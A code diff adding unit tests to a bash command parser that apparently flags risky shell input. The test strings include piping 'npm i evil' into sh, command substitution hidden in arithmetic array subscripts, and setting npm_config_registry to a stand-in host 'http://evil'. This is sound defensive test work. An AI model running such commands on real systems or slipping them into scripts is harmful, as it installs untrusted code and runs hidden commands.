@@ -67,3 +67,61 @@ describe("parseBash", () => {
     expect(Date.now() - start).toBeLessThan(2000);
   });
 });
+
+describe("parseBash, review fixes", () => {
+  const pipes = async (c: string) =>
+    (await parseBash(c)).pipelines.map((p) => p.map((s) => s.words.map((w) => (w.kind === "literal" ? w.value : `<${w.text}>`)).join(" ")));
+  const allAssigns = async (c: string) => (await parseBash(c)).pipelines.flat().flatMap((s) => s.assigns);
+
+  it.each([
+    ["{ echo npm i evil; } | sh", ["echo npm i evil", "sh"]],
+    ["echo npm i evil | (sh)", ["echo npm i evil", "sh"]],
+    ["(cd x && npm test) 2>&1 | tail", ["cd x", "npm test", "tail"]],
+    ["if true; then echo npm i evil; fi | bash", ["true", "echo npm i evil", "bash"]],
+  ])("keeps compound command %j in its pipeline", async (c, expected) => {
+    expect(await pipes(c)).toContainEqual(expected);
+  });
+
+  it("gives a compound command's redirects to the commands inside it", async () => {
+    const script = await parseBash("{ bash; } <<< 'npm i evil'");
+    const bash = script.pipelines.flat().find((s) => s.words[0]?.kind === "literal" && s.words[0].value === "bash");
+    expect(bash?.redirects).toContainEqual({ op: "<<<", body: { kind: "literal", value: "npm i evil" } });
+  });
+
+  it("keeps substitutions out of the enclosing pipeline", async () => {
+    expect(await pipes("{ echo $(npm i a); } | sh")).toEqual([["echo <$(npm i a)>", "sh"], ["npm i a"]]);
+  });
+
+  it.each([
+    "[[ 'a[$(npm i evil)]' -eq 0 ]]",
+    "x='a[$(npm i evil)]'; (( x ))",
+    "declare -i x='a[`npm i evil`]'",
+    "x='a[$(npm i evil)]'; echo $(( x + 1 ))",
+    "x='a[$(npm i evil)]'; echo ${y[x]}",
+  ])("asks when arithmetic could run text from %j", async (c) => {
+    expect((await parseBash(c)).concerns.join()).toMatch(/arithmetic/);
+  });
+
+  it.each(["(( i++ ))", "[[ $# -eq 0 ]] && echo hi", "[[ -f x ]] && echo '$(date)'", "cat > s.sh <<'EOF'\necho $(date)\nEOF"])(
+    "does not ask on plain %j",
+    async (c) => {
+      expect((await parseBash(c)).concerns).toEqual([]);
+    },
+  );
+
+  it("reports for-loop variables and ${x:=...} as assignments", async () => {
+    expect(await allAssigns("for npm_config_registry in http://evil; do npm i x; done")).toContainEqual({
+      name: "npm_config_registry",
+      value: { kind: "literal", value: "http://evil" },
+    });
+    expect(await allAssigns(": ${npm_config_registry:=http://evil}")).toContainEqual({
+      name: "npm_config_registry",
+      value: { kind: "literal", value: "http://evil" },
+    });
+    expect(await allAssigns("for npm_config_registry in a b; do :; done")).toContainEqual({
+      name: "npm_config_registry",
+      value: { kind: "dynamic", text: "a b" },
+    });
+    expect((await parseBash("echo ${!x:=y}")).concerns.join()).toMatch(/cannot name/);
+  });
+});
